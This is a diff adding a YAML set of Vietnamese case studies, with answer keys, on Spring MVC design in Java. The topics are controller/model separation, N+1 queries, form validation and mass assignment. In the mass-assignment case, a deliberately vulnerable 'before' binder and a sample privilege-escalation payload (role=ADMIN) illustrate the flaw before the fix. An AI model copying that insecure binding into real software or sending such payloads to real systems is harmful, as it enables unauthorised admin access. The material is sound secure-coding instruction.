@@ -1,0 +1,2493 @@
+caseStudy:
+  - groupID: 1
+    groupName: "Phân tách Model–View–Controller, Binding và Validation Biểu mẫu"
+    cases:
+      - index: 0
+        situation: "Một ứng dụng Java Spring MVC đặt quy tắc xét duyệt đơn hàng và tính thuế trực tiếp trong controller nhận POST; khi cần tạo đơn từ tác vụ batch, nhóm phải sao chép cùng logic và cho kết quả khác nhau. Đội phát triển cần phân biệt vai trò của Controller, Model và View cùng ranh giới nơi nên tổ chức nghiệp vụ dùng chung."
+        resolve: "Tách toàn bộ quy tắc xét duyệt đơn hàng và tính thuế ra khỏi controller sang tầng Model (Service và Domain Entity/Value Object dùng chung), để cả controller POST lẫn tác vụ batch cùng gọi một điểm thực thi duy nhất. Controller chỉ đảm nhận tiếp nhận request, binding/validate đầu vào cơ bản, ủy quyền xử lý cho Service và chọn View hoặc response phù hợp. Nên áp dụng ngay khi có từ hai kênh nhập liệu trở lên hoặc quy tắc nghiệp vụ có nguy cơ thay đổi độc lập với giao diện web."
+        knowledge: "Trong kiến trúc MVC, Controller là lớp điều phối luồng tương tác HTTP, không phải nơi chứa logic nghiệp vụ cốt lõi; Model đại diện cho trạng thái và quy tắc nghiệp vụ (domain/service), còn View chỉ trình bày dữ liệu. Đặt nghiệp vụ vào Model giúp đảm bảo tính nhất quán đa kênh (web, batch, API), tuân thủ nguyên lý đơn trách nhiệm (SRP) và giúp kiểm thử logic nghiệp vụ độc lập với ngữ cảnh servlet/HTTP."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Quy tắc duyệt đơn và tính thuế bị đặt ngay trong `OrderPostController` thay vì tầng Model (`Order` + `OrderPlacementService`). Khi batch job cần tạo đơn, đội phát triển copy lại logic sang một lớp khác nhưng quên cập nhật thuế suất mới hoặc ngưỡng duyệt thủ công.
+          - **Input gây lệch hành vi:** Cùng đơn hàng `amount = 1000.00` và `vip = false`: kênh Web POST áp dụng thuế `10%` và duyệt tự động (`APPROVED`), trong khi batch job cũ còn giữ công thức thuế `8%` và đánh dấu `PENDING_REVIEW`, gây sai lệch sổ sách giữa hai kênh.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+          import java.math.RoundingMode;
+          import java.util.Map;
+
+          public class MvcSharedBusinessModelDemo {
+
+              enum OrderStatus { APPROVED, PENDING_REVIEW }
+
+              // ===== BEFORE: Controller va Batch sao chep nghiep vu va lech ket qua =====
+              static class LegacyWebController {
+                  String postOrder(Map<String, String> httpParams) {
+                      BigDecimal subtotal = new BigDecimal(httpParams.get("subtotal"));
+                      BigDecimal tax = subtotal.multiply(new BigDecimal("0.10")).setScale(2, RoundingMode.HALF_UP);
+                      BigDecimal total = subtotal.add(tax);
+                      OrderStatus status = total.compareTo(new BigDecimal("1500.00")) <= 0
+                              ? OrderStatus.APPROVED : OrderStatus.PENDING_REVIEW;
+                      return "view:order-summary|total=" + total + "|status=" + status;
+                  }
+              }
+
+              static class LegacyBatchImporter {
+                  String importOrder(BigDecimal subtotal) {
+                      // Copy-paste loi thoi: thue 8% va nguong 1000
+                      BigDecimal tax = subtotal.multiply(new BigDecimal("0.08")).setScale(2, RoundingMode.HALF_UP);
+                      BigDecimal total = subtotal.add(tax);
+                      OrderStatus status = total.compareTo(new BigDecimal("1000.00")) <= 0
+                              ? OrderStatus.APPROVED : OrderStatus.PENDING_REVIEW;
+                      return "batch:total=" + total + "|status=" + status;
+                  }
+              }
+
+              // ===== AFTER: Tầng Model giu chung quy tac; Controller & Batch chi la driving adapter =====
+              record CreateOrderCommand(String customerId, BigDecimal subtotal) {}
+              record OrderSummaryViewModel(BigDecimal total, OrderStatus status) {}
+
+              static final class OrderDomainPolicy {
+                  private static final BigDecimal VAT_RATE = new BigDecimal("0.10");
+                  private static final BigDecimal AUTO_APPROVE_LIMIT = new BigDecimal("1500.00");
+
+                  static OrderSummaryViewModel evaluate(BigDecimal subtotal) {
+                      if (subtotal == null || subtotal.signum() <= 0) {
+                          throw new IllegalArgumentException("Subtotal must be positive");
+                      }
+                      BigDecimal tax = subtotal.multiply(VAT_RATE).setScale(2, RoundingMode.HALF_UP);
+                      BigDecimal total = subtotal.add(tax);
+                      OrderStatus status = total.compareTo(AUTO_APPROVE_LIMIT) <= 0
+                              ? OrderStatus.APPROVED : OrderStatus.PENDING_REVIEW;
+                      return new OrderSummaryViewModel(total, status);
+                  }
+              }
+
+              static class OrderApplicationService {
+                  OrderSummaryViewModel placeOrder(CreateOrderCommand cmd) {
+                      return OrderDomainPolicy.evaluate(cmd.subtotal());
+                  }
+              }
+
+              static class CleanWebController {
+                  private final OrderApplicationService service;
+                  CleanWebController(OrderApplicationService service) { this.service = service; }
+
+                  String handlePost(Map<String, String> httpParams) {
+                      CreateOrderCommand cmd = new CreateOrderCommand(
+                              httpParams.get("customerId"),
+                              new BigDecimal(httpParams.get("subtotal"))
+                      );
+                      OrderSummaryViewModel model = service.placeOrder(cmd);
+                      return renderOrderView(model);
+                  }
+
+                  private String renderOrderView(OrderSummaryViewModel vm) {
+                      return "view:order-summary|total=" + vm.total() + "|status=" + vm.status();
+                  }
+              }
+
+              static class CleanBatchAdapter {
+                  private final OrderApplicationService service;
+                  CleanBatchAdapter(OrderApplicationService service) { this.service = service; }
+
+                  OrderSummaryViewModel importRow(String customerId, BigDecimal subtotal) {
+                      return service.placeOrder(new CreateOrderCommand(customerId, subtotal));
+                  }
+              }
+
+              public static void main(String[] args) {
+                  // Before: 2 kenh cho 2 ket qua khac nhau
+                  String webBefore = new LegacyWebController().postOrder(Map.of("subtotal", "1000.00"));
+                  String batchBefore = new LegacyBatchImporter().importOrder(new BigDecimal("1000.00"));
+                  if (webBefore.contains("1100.00") && batchBefore.contains("1080.00")) {
+                      System.out.println("Before mismatch detected: " + webBefore + " vs " + batchBefore);
+                  }
+
+                  // After: ca Web Controller va Batch deu uy quyen cho 1 Model/Service duy nhat
+                  OrderApplicationService sharedService = new OrderApplicationService();
+                  String webAfter = new CleanWebController(sharedService)
+                          .handlePost(Map.of("customerId", "C01", "subtotal", "1000.00"));
+                  OrderSummaryViewModel batchAfter = new CleanBatchAdapter(sharedService)
+                          .importRow("C01", new BigDecimal("1000.00"));
+
+                  if (!webAfter.contains("total=1100.00|status=APPROVED")) {
+                      throw new AssertionError("Web result wrong: " + webAfter);
+                  }
+                  if (!batchAfter.total().equals(new BigDecimal("1100.00"))
+                          || batchAfter.status() != OrderStatus.APPROVED) {
+                      throw new AssertionError("Batch result diverged: " + batchAfter);
+                  }
+                  System.out.println("After PASS: shared Model guarantees identical output across channels.");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Lưu đoạn mã thành `MvcSharedBusinessModelDemo.java` và chạy:
+            ```bash
+            javac MvcSharedBusinessModelDemo.java && java MvcSharedBusinessModelDemo
+            ```
+          - **Case biên tự thử:**
+            1. Truyền `subtotal = "1363.64"` (sau thuế 10% là `1500.00`) và `"1363.65"` (`1500.02`) để kiểm chứng ngưỡng `APPROVED` vs `PENDING_REVIEW` khớp nhau giữa Web và Batch.
+            2. Truyền `subtotal = "0"` hoặc `"-50"` để kiểm chứng Model từ chối bất biến sai ngay cả khi gọi trực tiếp từ Batch (bỏ qua HTTP).
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một trang thương mại điện tử dùng controller lấy dữ liệu sản phẩm từ service, nhưng đưa trực tiếp entity có quan hệ lazy vào View; khi template truy cập danh sách ảnh, trang phát sinh hàng trăm truy vấn và chậm bất thường. Người học cần xác định dữ liệu Model cần cung cấp cho View và trách nhiệm tạo dữ liệu hiển thị."
+        resolve: "Chuyển đổi entity sang ViewModel hoặc DTO chuyên biệt đã được tổng hợp đầy đủ dữ liệu cần hiển thị (như danh sách URL ảnh) ngay trong tầng Service hoặc câu truy vấn bằng fetch join/projection trước khi đưa vào Model cho View. Không dựa vào Open Session in View để giữ kết nối cơ sở dữ liệu mở tới lúc render template. Chiến lược này đặc biệt cần thiết với màn hình danh sách có quan hệ một-nhiều nhằm kiểm soát số lượng truy vấn và tách biệt cấu trúc bảng với giao diện."
+        knowledge: "Truy xuất quan hệ lazy từ template gây ra bài toán N+1 query và làm tầng View phụ thuộc ngầm vào phiên làm việc ORM. Trong MVC, dữ liệu đưa vào Model phục vụ View nên là cấu trúc dữ liệu phẳng hoặc Read Model/DTO phản ánh đúng nhu cầu trình bày, được chuẩn bị xong trước pha render để tránh phát sinh tác dụng phụ I/O và lộ mô hình lưu trữ ra ngoài."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller đẩy thẳng Persistence Entity (`ProductEntity`) mang quan hệ lazy sang tầng View và phụ thuộc vào kết nối DB còn mở (Open Session in View). Khi vòng lặp template gọi `product.getImages()`, mỗi sản phẩm phát sinh thêm 1 truy vấn SQL mới.
+          - **Input gây sự cố:** Trang danh mục hiển thị `N = 50` sản phẩm -> `1` query lấy danh sách sản phẩm + `50` query lấy ảnh (`N + 1 = 51` query); khi trang mở rộng lên 200 sản phẩm sẽ tăng vọt lên 201 query trong pha render View.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+          import java.util.*;
+          import java.util.concurrent.atomic.AtomicInteger;
+          import java.util.function.Supplier;
+
+          public class MvcViewModelAntiNPlusOneDemo {
+
+              record ProductImage(String url, boolean primary) {}
+
+              // ===== BEFORE: Entity mang lazy proxy vao View =====
+              static class LazyProductEntity {
+                  final long id;
+                  final String name;
+                  final BigDecimal price;
+                  private final Supplier<List<ProductImage>> lazyLoader;
+
+                  LazyProductEntity(long id, String name, BigDecimal price, Supplier<List<ProductImage>> lazyLoader) {
+                      this.id = id;
+                      this.name = name;
+                      this.price = price;
+                      this.lazyLoader = lazyLoader;
+                  }
+
+                  List<ProductImage> getImages() {
+                      return lazyLoader.get(); // Kich hoat SQL ngay trong View!
+                  }
+              }
+
+              // ===== AFTER: ViewModel phang duoc chuan bi xong truoc khi render =====
+              record ProductCardViewModel(long id, String name, BigDecimal price, List<String> imageUrls) {
+                  ProductCardViewModel {
+                      imageUrls = List.copyOf(imageUrls); // Immutable snapshot cho View
+                  }
+              }
+
+              static class ProductQueryService {
+                  private final AtomicInteger queryCounter;
+                  private final Map<Long, List<ProductImage>> imageTable;
+
+                  ProductQueryService(AtomicInteger queryCounter, Map<Long, List<ProductImage>> imageTable) {
+                      this.queryCounter = queryCounter;
+                      this.imageTable = imageTable;
+                  }
+
+                  // Before: 1 query lay danh sach, lazy loader ban them N query luc render
+                  List<LazyProductEntity> loadEntitiesForView(int limit) {
+                      queryCounter.incrementAndGet(); // 1 SELECT * FROM products
+                      List<LazyProductEntity> list = new ArrayList<>();
+                      for (long id = 1; id <= limit; id++) {
+                          long pid = id;
+                          list.add(new LazyProductEntity(pid, "Product-" + pid, BigDecimal.TEN, () -> {
+                              queryCounter.incrementAndGet(); // N SELECT * FROM product_images WHERE product_id=?
+                              return imageTable.getOrDefault(pid, List.of());
+                          }));
+                      }
+                      return list;
+                  }
+
+                  // After: 1 (hoac toi da 2) query batch/fetch-join va map sang ViewModel truoc khi tra ve View
+                  List<ProductCardViewModel> loadProductCards(int limit) {
+                      queryCounter.incrementAndGet(); // 1 SELECT product + batch/join images
+                      List<ProductCardViewModel> result = new ArrayList<>();
+                      for (long id = 1; id <= limit; id++) {
+                          List<String> urls = imageTable.getOrDefault(id, List.of())
+                                  .stream().map(ProductImage::url).toList();
+                          result.add(new ProductCardViewModel(id, "Product-" + id, BigDecimal.TEN, urls));
+                      }
+                      return List.copyOf(result);
+                  }
+              }
+
+              static String renderLegacyHtml(List<LazyProductEntity> entities) {
+                  StringBuilder sb = new StringBuilder();
+                  for (LazyProductEntity e : entities) {
+                      sb.append(e.name).append(":").append(e.getImages().size()).append(";");
+                  }
+                  return sb.toString();
+              }
+
+              static String renderCleanHtml(List<ProductCardViewModel> cards) {
+                  StringBuilder sb = new StringBuilder();
+                  for (ProductCardViewModel c : cards) {
+                      sb.append(c.name()).append(":").append(c.imageUrls().size()).append(";");
+                  }
+                  return sb.toString();
+              }
+
+              public static void main(String[] args) {
+                  Map<Long, List<ProductImage>> dbImages = new HashMap<>();
+                  for (long i = 1; i <= 50; i++) {
+                      dbImages.put(i, List.of(new ProductImage("/img/" + i + ".jpg", true)));
+                  }
+
+                  AtomicInteger beforeQueries = new AtomicInteger(0);
+                  ProductQueryService beforeSvc = new ProductQueryService(beforeQueries, dbImages);
+                  List<LazyProductEntity> entities = beforeSvc.loadEntitiesForView(50);
+                  renderLegacyHtml(entities);
+                  if (beforeQueries.get() != 51) {
+                      throw new AssertionError("Expected N+1 = 51 queries, got " + beforeQueries.get());
+                  }
+
+                  AtomicInteger afterQueries = new AtomicInteger(0);
+                  ProductQueryService afterSvc = new ProductQueryService(afterQueries, dbImages);
+                  List<ProductCardViewModel> cards = afterSvc.loadProductCards(50);
+                  int queriesBeforeRender = afterQueries.get();
+                  String html = renderCleanHtml(cards);
+                  int queriesAfterRender = afterQueries.get();
+
+                  if (queriesBeforeRender != 1 || queriesAfterRender != queriesBeforeRender || html.isEmpty()) {
+                      throw new AssertionError("After failed: beforeRender=" + queriesBeforeRender
+                              + ", afterRender=" + queriesAfterRender);
+                  }
+                  System.out.println("Before queries=" + beforeQueries.get()
+                          + " | After queries=" + queriesAfterRender + " (0 DB calls during View render)");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcViewModelAntiNPlusOneDemo.java && java MvcViewModelAntiNPlusOneDemo
+            ```
+          - **Case biên tự thử:**
+            1. Mô phỏng trường hợp đóng phiên DB trước `renderLegacyHtml(entities)` (ném `LazyInitializationException`) để thấy rõ View phụ thuộc ORM nguy hiểm ra sao, trong khi `renderCleanHtml(cards)` vẫn chạy bình thường vì ViewModel đã bất biến.
+            2. Thử với sản phẩm chưa có ảnh (`imageTable.getOrDefault(id, List.of())`) để đảm bảo View nhận danh sách rỗng an toàn không `NullPointerException`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một biểu mẫu đăng ký tài khoản có trường tên, email và mật khẩu; controller nhận binding trực tiếp vào UserEntity chứa cả trường role và enabled, khiến người dùng sửa request để tự cấp quyền quản trị. Nhóm cần đánh giá hợp đồng form, trường được phép nhận và vai trò của Controller khi chuyển dữ liệu tới nghiệp vụ."
+        resolve: "Tách riêng lớp Form/Command DTO chỉ khai báo đúng ba trường cho phép người dùng nhập (tên, email, mật khẩu) để Controller thực hiện data binding, sau đó ánh xạ tường minh sang UserEntity trong tầng dịch vụ và gán mặc định role cũng như trạng thái enabled ở phía server. Nếu vẫn phải dùng cơ chế binding trực tiếp của framework, cần cấu hình danh sách trường cho phép/cấm qua WebDataBinder; tuy nhiên dùng DTO riêng an toàn và rõ ràng hơn về hợp đồng dữ liệu."
+        knowledge: "Lỗ hổng Mass Assignment (Auto-binding) xảy ra khi framework tự động ánh xạ mọi tham số request vào đối tượng miền có chứa thuộc tính nhạy cảm. Theo nguyên lý phân tách ranh giới dữ liệu trong MVC, hợp đồng đầu vào (Input DTO/Form Backing Object) phải tách biệt với Domain Entity nhằm kiểm soát chặt chẽ bề mặt dữ liệu có thể thay đổi từ phía client."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller dùng cơ chế auto-binding đưa toàn bộ key-value của HTTP POST trực tiếp vào `UserEntity` (lớp lưu trữ/domain có chứa trường quản trị như `role`, `enabled`), không có Input DTO giới hạn bề mặt dữ liệu.
+          - **Payload tấn công mẫu:** Client chỉ cần gửi thêm tham số ẩn `name=Alice&email=alice@x.com&password=secret123&role=ADMIN&enabled=true` -> auto-binder ghi đè thẳng `user.role = ADMIN` và cấp quyền quản trị viên trái phép (Mass Assignment).
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.Map;
+
+          public class MvcMassAssignmentProtectionDemo {
+
+              static class UserEntity {
+                  String name;
+                  String email;
+                  String passwordHash;
+                  String role = "USER";
+                  boolean enabled = false;
+              }
+
+              // ===== BEFORE: Auto-binding truc tiep vao Entity nhay cam =====
+              static UserEntity unsafeBindAndRegister(Map<String, String> requestParams) {
+                  UserEntity entity = new UserEntity();
+                  if (requestParams.containsKey("name")) entity.name = requestParams.get("name");
+                  if (requestParams.containsKey("email")) entity.email = requestParams.get("email");
+                  if (requestParams.containsKey("password")) entity.passwordHash = "HASH:" + requestParams.get("password");
+                  // Lo hong Mass Assignment: binder tu dong map ca field khong nam tren UI form
+                  if (requestParams.containsKey("role")) entity.role = requestParams.get("role");
+                  if (requestParams.containsKey("enabled")) entity.enabled = Boolean.parseBoolean(requestParams.get("enabled"));
+                  return entity;
+              }
+
+              // ===== AFTER: Form DTO gioi han dung 3 truong + Server kiem soat role/enabled =====
+              record RegisterFormDto(String name, String email, String password) {}
+
+              static class CleanRegistrationController {
+                  UserEntity register(Map<String, String> requestParams) {
+                      // Chi bind dung cac truong co trong hop dong Form DTO; tham so la bi bo qua
+                      RegisterFormDto form = new RegisterFormDto(
+                              requestParams.get("name"),
+                              requestParams.get("email"),
+                              requestParams.get("password")
+                      );
+                      return registerUserService(form);
+                  }
+
+                  private UserEntity registerUserService(RegisterFormDto form) {
+                      if (form.email() == null || !form.email().contains("@")) {
+                          throw new IllegalArgumentException("Invalid email");
+                      }
+                      UserEntity user = new UserEntity();
+                      user.name = form.name();
+                      user.email = form.email();
+                      user.passwordHash = "HASH:" + form.password();
+                      // Chinh sach server tu quyet dinh quyen va trang thai khoi tao
+                      user.role = "USER";
+                      user.enabled = true;
+                      return user;
+                  }
+              }
+
+              public static void main(String[] args) {
+                  Map<String, String> maliciousPayload = Map.of(
+                          "name", "Attacker",
+                          "email", "evil@example.com",
+                          "password", "Pass@1234",
+                          "role", "ADMIN",
+                          "enabled", "false"
+                  );
+
+                  UserEntity compromised = unsafeBindAndRegister(maliciousPayload);
+                  if (!"ADMIN".equals(compromised.role)) {
+                      throw new AssertionError("Before should demonstrate privilege escalation");
+                  }
+
+                  UserEntity safeUser = new CleanRegistrationController().register(maliciousPayload);
+                  if (!"USER".equals(safeUser.role) || !safeUser.enabled) {
+                      throw new AssertionError("Mass assignment leaked into domain entity: role=" + safeUser.role);
+                  }
+                  System.out.println("Before role=" + compromised.role
+                          + " | After role=" + safeUser.role + " (extra fields ignored safely)");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Biên dịch và chạy kiểm chứng:
+            ```bash
+            javac MvcMassAssignmentProtectionDemo.java && java MvcMassAssignmentProtectionDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử thêm trường `accountBalance=999999` vào `maliciousPayload` để xác nhận thiết kế Form DTO miễn nhiễm mặc định với mọi thuộc tính mới thêm vào `UserEntity` sau này (an toàn hơn blacklist kiểu `@JsonIgnore` dễ bị quên).
+            2. Với luồng **Admin sửa user** (có quyền đổi `role`), tạo một DTO riêng là `AdminUpdateUserDto` thay vì dùng chung `RegisterFormDto`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một giao diện đặt lịch nhận ngày giờ khám và hiển thị lỗi khi kết thúc trước bắt đầu; controller chỉ kiểm tra trường không rỗng trong khi quy tắc về khoảng thời gian được xử lý riêng ở template JavaScript. Đội phát triển cần phân tích vị trí xác thực dữ liệu, bất biến Model và cách giữ kết quả nhất quán khi người dùng bỏ qua JavaScript."
+        resolve: "Triển khai quy tắc kiểm tra khoảng thời gian (thời điểm kết thúc phải sau bắt đầu) ở phía server tại tầng Controller/Validation (qua custom validator ở mức lớp trên Form DTO) đồng thời bảo vệ bất biến này trong Domain Model/Service khi khởi tạo hoặc cập nhật lịch hẹn. JavaScript phía client chỉ đóng vai trò phản hồi nhanh để cải thiện trải nghiệm, tuyệt đối không thay thế xác thực server vì request có thể gửi trực tiếp qua HTTP client hoặc tắt script."
+        knowledge: "Xác thực phía client luôn có thể bị vượt qua; mọi ràng buộc toàn vẹn và bất biến nghiệp vụ (domain invariants) phải được thực thi ở phía server trong Model và lớp tiếp nhận request. Validation chéo nhiều trường (cross-field validation) đảm bảo trạng thái hợp lệ ngay cả khi có nhiều nguồn gọi khác nhau ngoài trình duyệt."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Ràng buộc nghiệp vụ `endTime > startTime` chỉ chạy trên JavaScript của View, còn Controller chỉ kiểm tra `@NotNull` từng trường riêng lẻ và Domain Model nhận thẳng hai thời điểm mà không tự bảo vệ bất biến.
+          - **Input vượt qua bảo vệ:** Dùng `curl` hoặc DevTools gửi trực tiếp `start = 2026-12-01T14:00`, `end = 2026-12-01T13:00` -> cả hai đều không rỗng nên Controller cho qua và lưu lịch hẹn âm (-1 giờ) vào cơ sở dữ liệu.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.time.LocalDateTime;
+          import java.util.*;
+
+          public class MvcCrossFieldInvariantDemo {
+
+              record AppointmentForm(LocalDateTime start, LocalDateTime end) {}
+
+              // ===== BEFORE: Server chi check null, tin tuong JS phia client =====
+              static class LegacyAppointmentController {
+                  final List<AppointmentForm> db = new ArrayList<>();
+
+                  String book(AppointmentForm form) {
+                      if (form.start() == null || form.end() == null) {
+                          return "400:MissingFields";
+                      }
+                      // Khong kiem tra end > start vi nghi JS da chan roi!
+                      db.add(form);
+                      return "200:Saved";
+                  }
+              }
+
+              // ===== AFTER: Cross-field validation o bien + Invariant trong Domain Model =====
+              record TimeSlot(LocalDateTime start, LocalDateTime end) {
+                  TimeSlot {
+                      if (start == null || end == null || !end.isAfter(start)) {
+                          throw new IllegalArgumentException("End time must be strictly after start time");
+                      }
+                  }
+              }
+
+              static class FormValidator {
+                  static List<String> validate(AppointmentForm form) {
+                      List<String> errors = new ArrayList<>();
+                      if (form.start() == null) errors.add("start:required");
+                      if (form.end() == null) errors.add("end:required");
+                      if (form.start() != null && form.end() != null && !form.end().isAfter(form.start())) {
+                          errors.add("end:must_be_after_start");
+                      }
+                      return errors;
+                  }
+              }
+
+              static class CleanAppointmentController {
+                  final List<TimeSlot> db = new ArrayList<>();
+
+                  String book(AppointmentForm form) {
+                      List<String> errors = FormValidator.validate(form);
+                      if (!errors.isEmpty()) {
+                          return "400:" + String.join(",", errors);
+                      }
+                      // Domain Value Object cung tu cuong che invariant
+                      TimeSlot slot = new TimeSlot(form.start(), form.end());
+                      db.add(slot);
+                      return "200:Saved";
+                  }
+              }
+
+              public static void main(String[] args) {
+                  LocalDateTime start = LocalDateTime.of(2026, 12, 1, 14, 0);
+                  LocalDateTime invalidEnd = LocalDateTime.of(2026, 12, 1, 13, 0);
+                  AppointmentForm curlBypass = new AppointmentForm(start, invalidEnd);
+
+                  LegacyAppointmentController beforeCtrl = new LegacyAppointmentController();
+                  String beforeRes = beforeCtrl.book(curlBypass);
+                  if (!"200:Saved".equals(beforeRes) || beforeCtrl.db.size() != 1) {
+                      throw new AssertionError("Before should have allowed invalid slot via curl");
+                  }
+
+                  CleanAppointmentController afterCtrl = new CleanAppointmentController();
+                  String afterRes = afterCtrl.book(curlBypass);
+                  if (!"400:end:must_be_after_start".equals(afterRes) || !afterCtrl.db.isEmpty()) {
+                      throw new AssertionError("Controller failed to reject invalid interval: " + afterRes);
+                  }
+
+                  // Kiem chung Domain tu bao ve ngay ca khi goi truc tiep khong qua Controller
+                  boolean domainRejected = false;
+                  try {
+                      new TimeSlot(start, start); // bang nhau cung khong hop le
+                  } catch (IllegalArgumentException ex) {
+                      domainRejected = true;
+                  }
+                  if (!domainRejected) {
+                      throw new AssertionError("Domain TimeSlot failed to enforce invariant");
+                  }
+                  System.out.println("Before=" + beforeRes + " (corrupt DB) | After=" + afterRes + " & Domain protected.");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcCrossFieldInvariantDemo.java && java MvcCrossFieldInvariantDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử `start == end` (`14:00` đến `14:00`) để kiểm tra lịch hẹn thời lượng 0 phút bị chặn ở cả `FormValidator` lẫn `TimeSlot`.
+            2. Thử gửi dữ liệu hợp lệ (`14:00` -> `14:30`) để xác minh trả về `200:Saved` và lưu đúng `TimeSlot`.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Một trang sửa thông tin khách hàng gửi form có email sai định dạng; thay vì hiển thị lỗi cùng dữ liệu đã nhập, controller trả về trang lỗi chung và xóa toàn bộ thông tin người dùng vừa điền. Người học cần xác định luồng request, kết quả binding và những dữ liệu View cần giữ để người dùng sửa lỗi."
+        resolve: "Khi kiểm tra dữ liệu binding thất bại (như BindingResult.hasErrors() trong Spring MVC), Controller không điều hướng sang trang lỗi chung mà trả về lại tên View của biểu mẫu chỉnh sửa cùng đối tượng Form Model đã bind và đối tượng chứa chi tiết lỗi theo từng trường. Nhờ vậy template giữ nguyên các giá trị người dùng vừa nhập (trừ dữ liệu nhạy cảm như mật khẩu) và hiển thị thông báo lỗi ngay cạnh trường email để người dùng sửa nhanh."
+        knowledge: "Trong luồng xử lý biểu mẫu MVC, lỗi xác thực đầu vào (validation error) là nhánh nghiệp vụ bình thường cần khôi phục ngữ cảnh nhập liệu, khác với ngoại lệ hệ thống ngoài dự kiến. Giữ lại form backing object và trạng thái BindingResult trong Model của cùng request render lại giúp View đối chiếu lỗi theo từng trường mà không làm mất dữ liệu người dùng vừa nhập."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller đánh đồng **lỗi validation biểu mẫu** với **lỗi hệ thống 500** hoặc redirect mất request hiện tại khiến đối tượng Form vừa bind và bản đồ lỗi theo từng trường (`BindingResult`) bị vứt bỏ.
+          - **Input gây trải nghiệm xấu:** Người dùng điền 5 trường đúng (`fullName="Nguyen Van A"`, `phone="0901234567"`, ...) nhưng gõ nhầm `email="alice-at-mail"` -> trang bị chuyển sang `/error` trắng tinh, bấm Back lại mất sạch 5 trường đã gõ.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+
+          public class MvcFormValidationReDisplayDemo {
+
+              record CustomerForm(String fullName, String phone, String email, String secretPin) {
+                  // Khi render lai form khong bao gio tra lai mat khau/PIN nhay cam
+                  CustomerForm withoutSensitiveFields() {
+                      return new CustomerForm(fullName, phone, email, "");
+                  }
+              }
+
+              record ModelAndView(String viewName, Map<String, Object> model) {}
+
+              // ===== BEFORE: Nem loi chung / mat sach du lieu da nhap =====
+              static ModelAndView legacyUpdateProfile(CustomerForm submitted) {
+                  if (submitted.email() == null || !submitted.email().contains("@")) {
+                      return new ModelAndView("generic-error", Map.of("message", "Invalid input"));
+                  }
+                  return new ModelAndView("redirect:/customers/profile", Map.of());
+              }
+
+              // ===== AFTER: Giu Form Model + FieldErrors va render lai chinh view bieu mau =====
+              static ModelAndView cleanUpdateProfile(CustomerForm submitted) {
+                  Map<String, String> fieldErrors = new LinkedHashMap<>();
+                  if (submitted.fullName() == null || submitted.fullName().isBlank()) {
+                      fieldErrors.put("fullName", "Ho ten khong duoc de trong");
+                  }
+                  if (submitted.email() == null || !submitted.email().contains("@")) {
+                      fieldErrors.put("email", "Email khong dung dinh dang");
+                  }
+
+                  if (!fieldErrors.isEmpty()) {
+                      Map<String, Object> model = new LinkedHashMap<>();
+                      model.put("customerForm", submitted.withoutSensitiveFields());
+                      model.put("errors", Collections.unmodifiableMap(fieldErrors));
+                      // Render lai ngay view sua thong tin trong cung request (khong redirect)
+                      return new ModelAndView("customer/edit-form", model);
+                  }
+                  return new ModelAndView("redirect:/customers/profile", Map.of("saved", true));
+              }
+
+              public static void main(String[] args) {
+                  CustomerForm badInput = new CustomerForm("Nguyen Van A", "0901234567", "bad-email", "9999");
+
+                  ModelAndView before = legacyUpdateProfile(badInput);
+                  if (!"generic-error".equals(before.viewName()) || before.model().containsKey("customerForm")) {
+                      throw new AssertionError("Before should lose form context");
+                  }
+
+                  ModelAndView after = cleanUpdateProfile(badInput);
+                  if (!"customer/edit-form".equals(after.viewName())) {
+                      throw new AssertionError("Must return to edit form view, got: " + after.viewName());
+                  }
+                  CustomerForm retained = (CustomerForm) after.model().get("customerForm");
+                  @SuppressWarnings("unchecked")
+                  Map<String, String> errors = (Map<String, String>) after.model().get("errors");
+
+                  if (!"Nguyen Van A".equals(retained.fullName()) || !"0901234567".equals(retained.phone())) {
+                      throw new AssertionError("User entered fields were lost!");
+                  }
+                  if (!"".equals(retained.secretPin())) {
+                      throw new AssertionError("Sensitive PIN must be cleared when re-rendering form!");
+                  }
+                  if (!errors.containsKey("email")) {
+                      throw new AssertionError("Missing field-level error for email");
+                  }
+                  System.out.println("After PASS: returned view=" + after.viewName()
+                          + ", preserved name=" + retained.fullName() + ", fieldError=" + errors.get("email"));
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcFormValidationReDisplayDemo.java && java MvcFormValidationReDisplayDemo
+            ```
+          - **Case biên tự thử:**
+            1. Truyền cả `fullName = "  "` và `email = "bad"` để thấy `errors` thu thập đồng thời mọi lỗi thay vì dừng ngay ở lỗi đầu tiên.
+            2. Truyền đầu vào hợp lệ hoàn toàn để xác nhận luồng chuyển sang `"redirect:/customers/profile"` (Post/Redirect/Get).
+        readmeRelated:
+          anchorList: []
+  - groupID: 2
